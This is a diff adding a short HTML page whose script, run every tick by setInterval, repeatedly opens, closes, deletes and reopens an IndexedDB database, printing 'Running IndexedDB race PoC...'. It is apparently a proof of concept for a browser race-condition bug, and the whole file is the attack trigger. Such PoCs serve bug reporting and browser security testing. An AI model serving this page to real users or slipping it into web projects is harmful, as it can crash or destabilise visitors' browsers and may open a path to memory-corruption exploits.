@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+const DB_NAME = "race_db";
+
+function triggerRace() {
+    for (let i = 0; i < 100; i++) {
+        let req = indexedDB.open(DB_NAME, 1);
+
+        req.onsuccess = function(e) {
+            let db = e.target.result;
+
+            db.close();
+
+            indexedDB.deleteDatabase(DB_NAME);
+
+            indexedDB.open(DB_NAME, 1);
+        };
+    }
+}
+
+setInterval(triggerRace, 0);
+
+console.log("Running IndexedDB race PoC...");
+</script>
+</body>
+</html>
